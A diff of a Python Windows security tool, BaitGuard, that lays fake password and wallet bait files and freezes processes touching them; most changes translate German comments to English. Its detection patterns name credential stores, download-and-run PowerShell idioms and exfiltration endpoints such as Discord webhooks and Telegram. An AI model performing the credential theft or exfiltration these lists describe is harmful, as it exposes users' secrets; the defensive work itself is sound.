@@ -1,25 +1,25 @@
-"""BaitGuard - legt Koeder-Dateien (gefaelschte Passwoerter/Wallets) aus und friert
-jedes Programm ein, das eine davon anfasst. Normale Programme oeffnen diese Dateien nie.
+"""BaitGuard - places bait files (fake passwords/wallets) and freezes
+every program that touches one of them. Normal programs never open these files.
 
-Funktionsweise: Windows-Ueberwachung (Audit, Ereignis 4663) meldet jeden Zugriff auf die
-Koeder. BaitGuard abonniert diese Ereignisse live und haelt den Prozess an.
+How it works: Windows auditing (event 4663) reports every access to the
+baits. BaitGuard subscribes to these events live and suspends the process.
 
-Abgedeckte Angriffswege:
-  - Lesen / Kopieren / Hochladen           -> Lesezugriff wird gemeldet
-  - Verschieben, Umbenennen, Loeschen      -> Loesch-Zugriff wird gemeldet, Koeder wird neu ausgelegt
-  - Ordner des Koeders verschieben         -> Loesch-Zugriff auf den Ordner wird gemeldet
-  - Lesen nach dem Verschieben, Hardlink,  -> Datei wird an ihrer Datei-ID erkannt, nicht nur am Pfad
-    Schattenkopie (VSS)
-  - Rechte/Besitzer der Datei aendern      -> wird gemeldet
-  - Ueberwachung abschalten, Protokoll     -> Ereignis 4719/1102 wird gemeldet, alle 15 s Selbstpruefung
-    loeschen, Koeder-Ueberwachung entfernen   repariert und meldet
-  - Zugriff waehrend BaitGuard nicht lief  -> wird beim Start aus dem Windows-Protokoll nachgemeldet
-Grenzen: Ein Angreifer mit Admin-Rechten kann BaitGuard beenden oder die Platte roh lesen.
-Windows liefert die Ereignisse mit ca. 1 s Verzoegerung.
+Covered attack paths:
+  - Read / copy / upload                   -> read access is reported
+  - Move, rename, delete                   -> delete access is reported, bait is placed again
+  - Move the bait's folder                 -> delete access on the folder is reported
+  - Read after moving, hardlink,           -> file is recognized by its file ID, not only by path
+    shadow copy (VSS)
+  - Change permissions/owner of the file   -> is reported
+  - Turn off auditing, clear the log,      -> event 4719/1102 is reported, self-check every 15 s
+    remove bait auditing                      repairs and reports
+  - Access while BaitGuard was not running -> reported at startup from the Windows log
+Limits: An attacker with admin rights can kill BaitGuard or read the disk raw.
+Windows delivers the events with about 1 s delay.
 
-Start:       python baitguard.py            (fragt nach Admin-Rechten)
-Entfernen:   Button "Koeder entfernen" oder  python baitguard.py --uninstall
-Selbsttest:  python baitguard.py --selftest (ohne Admin, prueft nur die Logik)
+Start:       python baitguard.py            (asks for admin rights)
+Remove:      button "Remove baits" or       python baitguard.py --uninstall
+Self-test:   python baitguard.py --selftest (no admin, checks only the logic)
 """
 import contextlib
 import ctypes
@@ -38,11 +38,11 @@ import xml.etree.ElementTree as ET
 
 
 def _harden_environment():
-    """Systempfade von Windows selbst (Kernel/HKLM) statt aus Umgebungsvariablen. Benutzer-Variablen stehen in
-    HKCU\\Environment, jedes Programm des Benutzers kann sie setzen - und die geplante Aufgabe startet BaitGuard
-    MIT ADMIN-RECHTEN und genau diesen Variablen. Ein umgebogenes %ProgramFiles% liesse sonst eine fremde
-    MpCmdRun.exe als Admin laufen, %ProgramData% die Einstellungen beim Angreifer liegen, PSModulePath fremde
-    PowerShell-Module laden (bekannte UAC-Umgehung wie bei "SilentCleanup"/%windir%)."""
+    """System paths from Windows itself (kernel/HKLM) instead of environment variables. User variables live in
+    HKCU\\Environment, every program of the user can set them - and the scheduled task starts BaitGuard
+    WITH ADMIN RIGHTS and exactly these variables. A redirected %ProgramFiles% would otherwise run a foreign
+    MpCmdRun.exe as admin, %ProgramData% would put the settings at the attacker, PSModulePath would load foreign
+    PowerShell modules (known UAC bypass as with "SilentCleanup"/%windir%)."""
     import winreg
     k32 = ctypes.windll.kernel32
     buf = ctypes.create_unicode_buffer(260)
@@ -72,11 +72,11 @@ def _harden_environment():
                  "ProgramData": pd, "ALLUSERSPROFILE": pd, "ComSpec": os.path.join(s32, "cmd.exe"),
                  "PSModulePath": os.path.join(pf, "WindowsPowerShell", "Modules") + ";" + psm}.items():
         os.environ[k] = v
-    # Windows-Ordner zuerst: netsh/schtasks & Co. koennen nicht aus einem Benutzerordner kommen
+    # Windows folder first: netsh/schtasks & co. must not come from a user folder
     first = [s32, win, os.path.join(s32, "Wbem"), os.path.join(s32, "WindowsPowerShell", "v1.0")]
     rest = [p for p in os.environ.get("PATH", "").split(";") if p and os.path.normcase(p) not in map(os.path.normcase, first)]
     os.environ["PATH"] = ";".join(first + rest)
-    # Benutzerordner aus dem Anmelde-Token (HKLM ProfileList), nicht aus %USERPROFILE%
+    # User folder from the logon token (HKLM ProfileList), not from %USERPROFILE%
     k32.GetCurrentProcess.restype = ctypes.c_void_p
     tok, size, pb = ctypes.c_void_p(), ctypes.c_ulong(1024), ctypes.create_unicode_buffer(1024)
     if not ctypes.windll.advapi32.OpenProcessToken(ctypes.c_void_p(k32.GetCurrentProcess()), 0x0008, ctypes.byref(tok)):
@@ -91,7 +91,7 @@ def _harden_environment():
     os.environ["USERPROFILE"] = prof
     for k, sub in (("APPDATA", "AppData\\Roaming"), ("LOCALAPPDATA", "AppData\\Local"),
                    ("TEMP", "AppData\\Local\\Temp"), ("TMP", "AppData\\Local\\Temp")):
-        if not inside(os.environ.get(k)):  # sonst legt BaitGuard (Admin) Koeder/Profile z. B. in C:\Windows an
+        if not inside(os.environ.get(k)):  # otherwise BaitGuard (admin) places baits/profiles e.g. in C:\Windows
             os.environ[k] = os.path.join(prof, sub)
 
 
@@ -101,7 +101,7 @@ SYSTEM32 = os.path.join(os.environ.get("SystemRoot", "C:\\Windows"), "System32")
 
 
 def sysexe(name):
-    """Windows-Programm immer mit vollem Pfad: nie eine gleichnamige Datei aus dem aktuellen Ordner."""
+    """Windows program always with full path: never a file of the same name from the current folder."""
     return os.path.join(SYSTEM32, name)
 
 
@@ -109,20 +109,20 @@ POWERSHELL = os.path.join(SYSTEM32, "WindowsPowerShell", "v1.0", "powershell.exe
 
 
 def powershell(script, modules, **kw):
-    """Admin-PowerShell nur mit Windows-eigenen Modulen, per festem Pfad geladen. Automatisches Laden ist aus:
-    sonst gewaenne ein Modul aus Dokumente\\WindowsPowerShell\\Modules (beschreibbar fuer jedes Programm)."""
+    """Admin PowerShell only with Windows' own modules, loaded by fixed path. Auto-loading is off:
+    otherwise a module from Documents\\WindowsPowerShell\\Modules (writable by every program) would win."""
     mdir = os.path.join(SYSTEM32, "WindowsPowerShell", "v1.0", "Modules")
     pre = "$PSModuleAutoLoadingPreference='None';" + "".join(
         f"Import-Module '{os.path.join(mdir, m)}' -ErrorAction Stop;" for m in modules)
     return subprocess.run([POWERSHELL, "-NoProfile", "-NonInteractive", "-Command", pre + script], **kw)
 
 
-# Programm und Daten liegen dort, wo nur Admins schreiben duerfen. Sonst koennte Malware ohne
-# Admin-Rechte das Programm austauschen, das beim Start mit Admin-Rechten laeuft.
+# Program and data live where only admins may write. Otherwise malware without
+# admin rights could replace the program that runs with admin rights at startup.
 def install_dir(value=None):
-    """Installationsordner: im Setup waehlbar, steht in HKLM (nur Admins schreiben dort); das Setup riegelt ihn
-    ab. Nur ein Ordner namens BaitGuard auf einem Laufwerk zaehlt, nie eine Laufwerkswurzel oder ein Netzpfad:
-    die Deinstallation loescht diesen Ordner."""
+    """Install folder: selectable in setup, stored in HKLM (only admins write there); setup locks it
+    down. Only a folder named BaitGuard on a drive counts, never a drive root or a network path:
+    uninstall deletes this folder."""
     default = os.path.join(os.environ.get("ProgramFiles", "C:\\Program Files"), "BaitGuard")
     if value is None:
         try:
@@ -147,8 +147,8 @@ LAST_SEEN = os.path.join(APP_DIR, "last_seen.txt")
 LOG = os.path.join(APP_DIR, "events.log")
 CLEAN_EXIT = os.path.join(APP_DIR, "clean_exit")
 UPDATER_MARK = os.path.join(APP_DIR, "updater_pid")
-HEARTBEAT = os.path.join(APP_DIR, "heartbeat")  # laufende Instanz tickt hier; die Minuten-Aufgabe ersetzt eine angehaltene
-HEARTBEAT_STALE = 90  # Sekunden ohne Tick -> Instanz gilt als haengend/angehalten
+HEARTBEAT = os.path.join(APP_DIR, "heartbeat")  # running instance ticks here; the per-minute task replaces a suspended one
+HEARTBEAT_STALE = 90  # seconds without tick -> instance counts as hung/suspended
 
 
 def beat():
@@ -159,7 +159,7 @@ def beat():
 
 
 def heartbeat_fresh():
-    """Tickt die laufende Instanz noch? Ein angehaltener (suspendierter) Prozess tickt nicht mehr."""
+    """Is the running instance still ticking? A suspended process no longer ticks."""
     try:
         return time.time() - os.path.getmtime(HEARTBEAT) < HEARTBEAT_STALE
     except OSError:
@@ -173,7 +173,7 @@ def heartbeat_loop():
 
 
 def mark_updater():
-    """Der Updater (Admin) traegt sich ein: PID, Pfad, Zeit. Mehrere Updates hintereinander bleiben alle gueltig (Nachmelden!)."""
+    """The updater (admin) registers itself: PID, path, time. Several updates in a row all stay valid (replay!)."""
     keep = []
     try:
         with open(UPDATER_MARK) as f:
@@ -186,7 +186,7 @@ def mark_updater():
 
 
 def is_updater(pid, path):
-    """True, wenn ein Updater mit genau dieser PID UND diesem Pfad in den letzten 24 h eingetragen wurde (Ordner nur fuer Admins schreibbar)."""
+    """True if an updater with exactly this PID AND this path was registered in the last 24 h (folder writable by admins only)."""
     try:
         with open(UPDATER_MARK) as f:
             for l in f.read().splitlines():
@@ -196,22 +196,22 @@ def is_updater(pid, path):
     except (OSError, ValueError):
         pass
     return False
-RETIRED = os.path.join(APP_DIR, "retired.json")  # Koeder, deren Ordner ein echtes Programm uebernommen hat
+RETIRED = os.path.join(APP_DIR, "retired.json")  # baits whose folder a real program has taken over
 GUARD_LOCK = threading.Lock()
 SYSMON_CHANNEL = "Microsoft-Windows-Sysmon/Operational"
 DEFENDER_CHANNEL = "Microsoft-Windows-Windows Defender/Operational"
 DEFENDER_PROVIDER = "Microsoft-Windows-Windows Defender"
 OWN_EXE = os.path.join(PROGRAM_DIR, "BaitGuard.exe").lower()
 MPCMDRUN = os.path.join(os.environ.get("ProgramFiles", "C:\\Program Files"), "Windows Defender", "MpCmdRun.exe")
-OWN_AUDIT_CHANGES = []  # UTC-Zeitpunkte, an denen BaitGuard selbst auditpol gesetzt hat (-> kein Alarm 4719)
-# Prozessrechte, mit denen man BaitGuard beenden, anhalten oder Code einschleusen kann
+OWN_AUDIT_CHANGES = []  # UTC times at which BaitGuard itself set auditpol (-> no 4719 alarm)
+# Process rights that allow killing, suspending or injecting code into BaitGuard
 PROC_TERMINATE, PROC_CREATE_THREAD, PROC_VM_WRITE, PROC_SUSPEND_RESUME = 0x1, 0x2, 0x20, 0x800
 DANGEROUS_PROC_ACCESS = PROC_TERMINATE | PROC_CREATE_THREAD | PROC_VM_WRITE | PROC_SUSPEND_RESUME
-FROZEN = {}  # pid -> Startzeit; von uns eingefrorene Prozesse
-FROZEN_THREADS = {}  # pid -> Thread-IDs beim Einfrieren
-DROPPERS = {}  # pid -> [pid, ...] mit eingefrorene Starter-Programme (gehen mit "Fortsetzen"/"Beenden" mit)
+FROZEN = {}  # pid -> start time; processes frozen by us
+FROZEN_THREADS = {}  # pid -> thread IDs at freeze time
+DROPPERS = {}  # pid -> [pid, ...] co-frozen launcher programs (go along with "Resume"/"Kill")
 STOPPING = threading.Event()
-# Audit-Unterkategorie "Dateisystem" per GUID, weil der Name auf deutschem Windows anders heisst.
+# Audit subcategory "File System" by GUID, because the name differs on German Windows.
 FILE_SYSTEM_AUDIT = "{0CCE921D-69AE-11D9-BED3-505054503030}"
 NS = {"e": "http://schemas.microsoft.com/win/2004/08/events/event"}
 
@@ -219,19 +219,19 @@ READ_DATA, WRITE_DATA, APPEND_DATA = 0x1, 0x2, 0x4
 DELETE, WRITE_DAC, WRITE_OWNER = 0x10000, 0x40000, 0x80000
 FILE_AUDIT = READ_DATA | WRITE_DATA | APPEND_DATA | DELETE | WRITE_DAC | WRITE_OWNER
 DELETE_CHILD = 0x40
-DIR_AUDIT = DELETE | DELETE_CHILD | WRITE_DAC | WRITE_OWNER  # kein Auflisten: macht Explorer staendig
+DIR_AUDIT = DELETE | DELETE_CHILD | WRITE_DAC | WRITE_OWNER  # no listing: Explorer does that constantly
 CHECK_SECONDS = 15
 
-# Windows-eigene Leser (Defender-Scan, Suchindex). Nur vertraut, wenn sie auch im Systemordner liegen,
-# sonst koennte sich Malware einfach "msmpeng.exe" nennen.
-SYSTEM_DIRS = {"c:\\windows", "c:\\windows\\system32", "c:\\windows\\syswow64",  # nur Admins schreiben
-               "c:\\windows\\system32\\wbem"}  # WmiPrvSE liest Festplatten-Infos fuer Hardware-Tools
+# Windows' own readers (Defender scan, search indexer). Trusted only if they also live in the system folder,
+# otherwise malware could simply call itself "msmpeng.exe".
+SYSTEM_DIRS = {"c:\\windows", "c:\\windows\\system32", "c:\\windows\\syswow64",  # only admins write here
+               "c:\\windows\\system32\\wbem"}  # WmiPrvSE reads disk info for hardware tools
 DEFENDER_DIRS = ("c:\\programdata\\microsoft\\windows defender\\platform\\",
                  "c:\\program files\\windows defender\\")
-# Installierte Programme und Windows-Apps (SearchHost, Widgets): nur Admins/TrustedInstaller schreiben dort
+# Installed programs and Windows apps (SearchHost, Widgets): only admins/TrustedInstaller write there
 ADMIN_PREFIXES = ("c:\\program files\\", "c:\\program files (x86)\\", "c:\\windows\\systemapps\\")
-WIN_PREFIX = "c:\\windows\\"  # nur TrustedInstaller schreibt in SystemApps: dort reicht der Ort
-# Signierte Programme, die ihren eigenen Passwort-/Cookie-Speicher lesen; jedes andere signierte = Warnung
+WIN_PREFIX = "c:\\windows\\"  # only TrustedInstaller writes to SystemApps: the location is enough there
+# Signed programs that read their own password/cookie store; any other signed one = warning
 STORE_OWNERS = {"Chrome": {"chrome.exe"}, "Edge": {"msedge.exe"}, "Brave": {"brave.exe"},
                 "Discord": {"discord.exe"}, "Telegram": {"telegram.exe"}, "Steam": {"steam.exe"},
                 "Roblox": {"robloxplayerbeta.exe", "robloxstudiobeta.exe", "robloxplayerlauncher.exe",
@@ -239,51 +239,51 @@ STORE_OWNERS = {"Chrome": {"chrome.exe"}, "Edge": {"msedge.exe"}, "Brave": {"bra
                 "Minecraft": {"minecraft.exe", "minecraftlauncher.exe"}}
 TRUSTED_NAMES = {"msmpeng.exe", "mpdefendercoreservice.exe", "nissrv.exe", "mssense.exe",
                  "searchindexer.exe", "searchprotocolhost.exe", "searchfilterhost.exe"}
-# Einfrieren dieser Prozesse wuerde Windows lahmlegen: nur warnen.
+# Freezing these processes would cripple Windows: only warn.
 NEVER_FREEZE = {"explorer.exe", "csrss.exe", "lsass.exe", "services.exe", "smss.exe",
                 "wininit.exe", "winlogon.exe", "svchost.exe", "dwm.exe"}
-# Signiert, aber fuehren beliebigen Fremdcode aus (Skripte): Signatur sagt nichts -> trotzdem einfrieren.
+# Signed, but run arbitrary foreign code (scripts): signature means nothing -> freeze anyway.
 SCRIPT_HOSTS = {"powershell.exe", "pwsh.exe", "powershell_ise.exe", "cmd.exe", "wscript.exe", "cscript.exe",
                 "mshta.exe", "rundll32.exe", "regsvr32.exe", "msbuild.exe", "installutil.exe", "regasm.exe",
                 "regsvcs.exe", "wmic.exe", "certutil.exe", "bitsadmin.exe", "curl.exe", "conhost.exe",
                 "python.exe", "pythonw.exe", "py.exe", "pyw.exe", "node.exe", "java.exe", "javaw.exe",
                 "autohotkey.exe", "autohotkey64.exe", "autoit3.exe", "autoit3_x64.exe", "msiexec.exe",
-                # signierte Windows-Werkzeuge, die Angreifer missbrauchen (LOLBAS): packen, einschleusen, ausfuehren
+                # signed Windows tools abused by attackers (LOLBAS): pack, inject, execute
                 "tar.exe", "mavinject.exe", "ttdinject.exe", "tttracer.exe", "scriptrunner.exe",
                 "syncappvpublishingserver.exe", "sudo.exe", "wuauclt.exe", "sdbinst.exe", "edit.exe"}
 PS_CHANNEL = "Microsoft-Windows-PowerShell/Operational"
 PROGRAM_DIRS = [os.environ.get("ProgramFiles", "C:\\Program Files"),
                 os.environ.get("ProgramFiles(x86)", "C:\\Program Files (x86)")]
-STORES = os.path.join(APP_DIR, "stores.json")  # echte Passwort-Speicher, auf die BaitGuard eine SACL gesetzt hat
+STORES = os.path.join(APP_DIR, "stores.json")  # real password stores on which BaitGuard has set a SACL
 STORE_ERRORS = set()
 FULL_SCAN = {"checked": 0.0, "last": None, "running": False}
-SETTINGS_FILE = os.path.join(APP_DIR, "settings.json")  # liegt im gesperrten Datenordner: nur Admins aendern
+SETTINGS_FILE = os.path.join(APP_DIR, "settings.json")  # lives in the locked data folder: only admins change it
 DEFAULT_SETTINGS = {"reaction": "freeze", "block_internet": True, "guard_stores": True, "guard_clipboard": True,
                     "guard_autostart": True, "guard_dns": True, "guard_powershell": True, "full_scan": True,
                     "full_scan_days": 30, "log_info": True, "weekly_report": False, "quarantine": True,
                     "guard_ransom": True, "language": "auto"}
 REACTIONS = ("freeze", "kill", "warn")
-LANGS = ("auto", "de", "en", "es", "fr", "it", "nl", "pt", "pl", "tr", "ru")  # auto = Sprache von Windows
+LANGS = ("auto", "de", "en", "es", "fr", "it", "nl", "pt", "pl", "tr", "ru")  # auto = Windows language
 SCAN_DAYS = (7, 14, 30)
 SETTINGS = dict(DEFAULT_SETTINGS)
-VERSION = "1.0.4"  # muss zum Git-Tag passen (v1.0.0)
-GITHUB_REPO = "socialtommy/BaitGuard"  # "Besitzer/BaitGuard" - nach dem Hochladen eintragen, sonst Update ueber das lokale Skript
-QUARANTINE_DIR = os.path.join(APP_DIR, "quarantine")  # gesperrter Datenordner: nur Admins
+VERSION = "1.0.4"  # must match the git tag (v1.0.0)
+GITHUB_REPO = "socialtommy/BaitGuard"  # "owner/BaitGuard" - fill in after upload, otherwise update via the local script
+QUARANTINE_DIR = os.path.join(APP_DIR, "quarantine")  # locked data folder: admins only
 QUARANTINE = os.path.join(APP_DIR, "quarantine.json")
-# Ransomware-Verhalten (Sysmon 11/26): so viele Treffer in so vielen Sekunden -> einfrieren
+# Ransomware behavior (Sysmon 11/26): this many hits in this many seconds -> freeze
 RANSOM_LIMIT, RANSOM_WINDOW = 15, 20
 USER_DIRS = ("\\documents\\", "\\pictures\\", "\\desktop\\", "\\videos\\", "\\music\\",
-             "\\dokumente\\", "\\bilder\\")  # OneDrive benennt seine Ordner deutsch
+             "\\dokumente\\", "\\bilder\\")  # OneDrive names its folders in German
 DOC_EXT = (".doc", ".docx", ".xls", ".xlsx", ".ppt", ".pptx", ".pdf", ".txt", ".csv", ".rtf", ".odt", ".ods",
            ".jpg", ".jpeg", ".png", ".heic", ".psd", ".mp4", ".mov", ".zip", ".7z", ".rar")
 DOWNLOAD_EXT = (".crdownload", ".part", ".partial", ".download", ".tmp")
-ALLOWED = os.path.join(APP_DIR, "allowed.json")  # "Immer erlauben": [{"path", "sha256"}], nur Admins aendern
-_HASHES = {}  # (Pfad, Groesse, Aenderungszeit) -> SHA-256
-# harmlose Warnungen: Windows-Benachrichtigung statt Fenster, Schild bleibt gruen
+ALLOWED = os.path.join(APP_DIR, "allowed.json")  # "Always allow": [{"path", "sha256"}], only admins change it
+_HASHES = {}  # (path, size, mtime) -> SHA-256
+# harmless warnings: Windows notification instead of a window, shield stays green
 TOAST_ACTIONS = ("nur gewarnt (verifizierte App)", "nur gewarnt (Systemprozess)")
-WEEKLY = os.path.join(APP_DIR, "weekly.txt")  # Zeitpunkt des letzten Wochenberichts
+WEEKLY = os.path.join(APP_DIR, "weekly.txt")  # time of the last weekly report
 UI_FILE = os.path.join(getattr(sys, "_MEIPASS", os.path.dirname(os.path.abspath(__file__))), "ui", "dashboard.html")
-# "Ausfuehren"-Dialog/Explorer startet Skript-Programm mit Download/verstecktem Code = typischer ClickFix-Befehl
+# "Run" dialog/Explorer starts a script program with download/hidden code = typical ClickFix command
 CLICKFIX_HOSTS = {"powershell.exe", "pwsh.exe", "mshta.exe", "cmd.exe", "wscript.exe", "cscript.exe", "rundll32.exe",
                   "msiexec.exe", "curl.exe", "certutil.exe", "bitsadmin.exe", "regsvr32.exe", "conhost.exe"}
 CLICKFIX_RE = re.compile(r"\bhttps?:|\s-enc|frombase64string|\biex\b|invoke-expression|downloadstring"
@@ -293,7 +293,7 @@ PS_CRED = ("login data", "local state", "network\\cookies", "leveldb", "telegram
 PS_EXFIL = ("api.telegram.org", "discord.com/api/webhooks", "discordapp.com/api/webhooks", "uploadfile", "uploaddata",
             "uploadstring", "invoke-restmethod", "invoke-webrequest", "net.webclient", "pastebin.com", "transfer.sh",
             "gofile.io", "catbox.moe", "webhook.site")
-# Spiele/Tools fragen oft die eigene IP ab: zu schwaches Signal zum Einfrieren, nur Protokoll
+# Games/tools often query their own IP: too weak a signal to freeze, log only
 IP_LOOKUP = ("ip-api.com", "ipinfo.io", "api.ipify.org", "icanhazip.com", "ipwho.is")
 
 FAKE_PASSWORDS = """Meine Passwoerter (NICHT LOESCHEN)
@@ -306,9 +306,9 @@ Binance:  maxm_trades / Bn9!xQ2lw#7
 Seed (Ledger Backup): ladder piano orbit fringe usual tackle mercy shadow cliff ozone garlic remind
 """
 
-CUSTOM = os.path.join(APP_DIR, "custom_baits.json")  # selbst angelegte Koeder: [{"path", "kind"}], nur Admins aendern
+CUSTOM = os.path.join(APP_DIR, "custom_baits.json")  # user-created baits: [{"path", "kind"}], only admins change it
 MAX_CUSTOM = 30
-# Keine Bilder/PDFs/Office: Explorer liest fuer Vorschaubilder deren Inhalt und wuerde Alarm ausloesen.
+# No images/PDFs/Office: Explorer reads their content for thumbnails and would trigger an alarm.
 BAIT_EXT = (".txt", ".csv", ".kdbx", ".dat", ".json", ".key", ".wallet", ".seco", ".ini", ".xml", ".log", ".bak")
 _RESERVED = {"CON", "PRN", "AUX", "NUL"} | {f"{p}{i}" for p in ("COM", "LPT") for i in range(1, 10)}
 
@@ -317,7 +317,7 @@ def _hex4():
     return os.urandom(2).hex()
 
 
-BAIT_KINDS = {  # Art -> (Standard-Dateiname, Inhalt)
+BAIT_KINDS = {  # kind -> (default file name, content)
     "passwords": ("Passwoerter.txt", lambda: FAKE_PASSWORDS.encode("utf-8")),
     "codes": ("2FA-Backup-Codes.txt", lambda: ("Google 2FA Backup-Codes\n" + "\n".join(
         f"{_hex4()} {_hex4()}" for _ in range(10))).encode()),
@@ -332,7 +332,7 @@ BAIT_KINDS = {  # Art -> (Standard-Dateiname, Inhalt)
 
 
 def bait_kind(path):
-    """Art eines Koeders ohne Programmordner (Desktop/Dokumente/eigene), sonst None."""
+    """Kind of a bait without a program folder (Desktop/Documents/custom), else None."""
     for c in load_json(CUSTOM, []):
         if isinstance(c, dict) and c.get("path") == path and c.get("kind") in BAIT_KINDS:
             return c["kind"]
@@ -349,7 +349,7 @@ def in_profile(path, profile=None):
 
 
 def custom_bait_problem(folder, name, kind, count, profile=None):
-    """Fehlercode fuer einen neuen eigenen Koeder, "" = ok. Name kommt aus dem Fenster: unsicher."""
+    """Error code for a new custom bait, "" = ok. Name comes from the window: untrusted."""
     if kind not in BAIT_KINDS or count >= MAX_CUSTOM:
         return "limit" if kind in BAIT_KINDS else "name"
     if (not isinstance(name, str) or not re.fullmatch(r'[^\\/:*?"<>|\x00-\x1f]{1,80}', name)
@@ -357,31 +357,31 @@ def custom_bait_problem(folder, name, kind, count, profile=None):
             or not name.lower().endswith(BAIT_EXT)):
         return "name"
     folder = os.path.abspath(folder or "")
-    if len(os.path.join(folder, name)) >= 250:  # ohne "LongPathsEnabled" scheitert Windows ab 260 Zeichen
+    if len(os.path.join(folder, name)) >= 250:  # without "LongPathsEnabled" Windows fails from 260 characters
         return "folder"
-    # Nur im eigenen Benutzerordner; OneDrive wuerde den Koeder synchronisieren (= lesen) -> Fehlalarm
+    # Only in the user's own folder; OneDrive would sync (= read) the bait -> false alarm
     if not os.path.isdir(folder) or not in_profile(os.path.join(folder, name), profile) or "onedrive" in folder.lower():
         return "folder"
     d = folder
-    while in_profile(d, profile):  # Junction im Pfad koennte BaitGuard (Admin) nach C:\Windows umlenken
+    while in_profile(d, profile):  # a junction in the path could redirect BaitGuard (admin) to C:\Windows
         if is_reparse(d):
             return "link"
         d = os.path.dirname(d)
     if os.path.lexists(os.path.join(folder, name)):
-        return "exists"  # nie eine echte Datei ueberschreiben
+        return "exists"  # never overwrite a real file
     return ""
 
 
 def custom_baits():
-    """Eigene Koeder aus der Datei - jeder Pfad wird erneut geprueft (die Datei koennte manipuliert sein):
-    nur im Benutzerordner, sichere Endung, keine Shell-Sonderzeichen."""
+    """Custom baits from the file - every path is checked again (the file could be tampered with):
+    only in the user folder, safe extension, no shell special characters."""
     return [c for c in load_json(CUSTOM, []) if isinstance(c, dict) and c.get("kind") in BAIT_KINDS
             and isinstance(c.get("path"), str) and in_profile(c["path"])
             and c["path"].lower().endswith(BAIT_EXT) and not re.search(r'[&|<>^"%\r\n]', c["path"])]
 
 
 def add_custom_bait(folder, name, kind, replaces=None):
-    """replaces: eigener Koeder, der gerade verschoben wird (zaehlt nicht doppelt gegen das Limit)."""
+    """replaces: custom bait that is being moved (does not count twice against the limit)."""
     custom = custom_baits()
     count = len(custom) - any(c["path"] == replaces for c in custom)
     err = custom_bait_problem(folder, name, kind, count)
@@ -396,7 +396,7 @@ def add_custom_bait(folder, name, kind, replaces=None):
 
 
 def delete_bait(path):
-    """Koeder entfernen. Standard-Koeder kommen auf die Liste "nicht neu auslegen"."""
+    """Remove a bait. Default baits go on the "do not place again" list."""
     state = load_state()
     entry = next((x for x in state if x.get("path") == path), None)
     if not entry:
@@ -419,7 +419,7 @@ def move_bait(path, folder):
     entry = next((x for x in load_state() if x.get("path") == path), None)
     kind = bait_kind(path) if entry and not entry.get("root") else None
     if not kind:
-        return "fixed" if entry else "gone"  # Koeder in Programmordnern (Wallets, Browser) bleiben, wo Diebe suchen
+        return "fixed" if entry else "gone"  # baits in program folders (wallets, browsers) stay where thieves look
     name = os.path.basename(path)
     custom = custom_baits()
     err = custom_bait_problem(folder, name, kind, len(custom) - any(c["path"] == path for c in custom))
@@ -434,23 +434,23 @@ def log(line):
         f.write(f"{datetime.datetime.now():%Y-%m-%d %H:%M:%S}  {line}\n")
 
 
-# ---------------------------------------------------------------- reine Logik (testbar)
+# ---------------------------------------------------------------- pure logic (testable)
 
 def parse_event(xml_text):
-    """Security-/Sysmon-Ereignis-XML -> dict(id, provider, object, pid, process, mask, failed, time, data)."""
+    """Security/Sysmon event XML -> dict(id, provider, object, pid, process, mask, failed, time, data)."""
     root = ET.fromstring(xml_text)
     data = {d.get("Name"): (d.text or "") for d in root.iterfind(".//e:EventData/e:Data", NS)}
     eid = root.find(".//e:System/e:EventID", NS)
     prov = root.find(".//e:System/e:Provider", NS)
     kw = root.find(".//e:System/e:Keywords", NS)
-    # Keyword-Bit "Audit Failure": Zugriff wurde verweigert (Koeder ist gesperrt)
+    # Keyword bit "Audit Failure": access was denied (bait is locked)
     failed = kw is not None and bool(int(kw.text or "0", 16) & 0x10000000000000)
     pid_text = data.get("ProcessId") or data.get("SourceProcessId") or ""
     t = root.find(".//e:System/e:TimeCreated", NS)
     when = None
     if t is not None and t.get("SystemTime"):
         stamp = t.get("SystemTime").rstrip("Z")
-        if "." in stamp:  # Windows liefert 7 Nachkommastellen, Python 3.10 kann max. 6
+        if "." in stamp:  # Windows delivers 7 decimal places, Python 3.10 handles max. 6
             head, frac = stamp.split(".")
             stamp = f"{head}.{frac[:6]}"
         when = datetime.datetime.fromisoformat(stamp).replace(tzinfo=datetime.timezone.utc)
@@ -471,7 +471,7 @@ def describe_mask(mask):
     return "gelesen"
 
 
-ACCESS_TEXT = {  # verstaendlicher Satz je Zugriffsart: (blockiert, durchgekommen)
+ACCESS_TEXT = {  # readable sentence per access type: (blocked, got through)
     "gelesen": ("wollte die Datei lesen – Windows hat es blockiert, nichts gestohlen", "hat die Datei gelesen"),
     "veraendert/ueberschrieben": ("wollte die Datei ändern – Windows hat es blockiert, die Datei ist unverändert",
                                   "hat die Datei geändert"),
@@ -487,8 +487,8 @@ def access_text(mask, failed):
 
 
 def in_system_dir(path):
-    """Liegt das Programm direkt in einem Ordner, in den nur Admins schreiben duerfen?
-    (Unterordner wie C:\\Windows\\Temp oder System32\\Tasks sind fuer jeden beschreibbar.)"""
+    """Does the program live directly in a folder that only admins may write to?
+    (Subfolders like C:\\Windows\\Temp or System32\\Tasks are writable by everyone.)"""
     p = (path or "").lower()
     return os.path.dirname(p) in SYSTEM_DIRS or p.startswith(DEFENDER_DIRS)
 
@@ -515,21 +515,21 @@ _SIGNED = {}
 
 
 def is_signed(path):
-    """Gueltige eingebettete Authenticode-Signatur (WinVerifyTrust, offline, Millisekunden)?
-    shortcut: Katalog-signierte Windows-Dateien gelten als unsigniert; die fassen keine Koeder an."""
+    """Valid embedded Authenticode signature (WinVerifyTrust, offline, milliseconds)?
+    shortcut: catalog-signed Windows files count as unsigned; they do not touch baits."""
     if not path or not os.path.isfile(path):
         return False
-    key = (path.lower(), os.path.getmtime(path), os.path.getsize(path))  # Austausch (auch bei gefaelschtem Zeitstempel) -> neu pruefen
+    key = (path.lower(), os.path.getmtime(path), os.path.getsize(path))  # replaced (even with faked timestamp) -> check again
     if key not in _SIGNED:
         action = _GUID(0x00AAC56B, 0xCD44, 0x11D0, (ctypes.c_ubyte * 8)(0x8C, 0xC2, 0x00, 0xC0, 0x4F, 0xC2, 0x95, 0xEE))
         fi = _WTFileInfo(ctypes.sizeof(_WTFileInfo), path, None, None)
         data = _WTData(cbStruct=ctypes.sizeof(_WTData), ui=2, union=1, file=ctypes.pointer(fi), state_action=1,
-                       prov_flags=0x1000)  # 2 = keine UI, 1 = Datei, 1 = pruefen, 0x1000 = nicht ins Internet
+                       prov_flags=0x1000)  # 2 = no UI, 1 = file, 1 = verify, 0x1000 = no internet
         wvt = ctypes.windll.wintrust.WinVerifyTrust
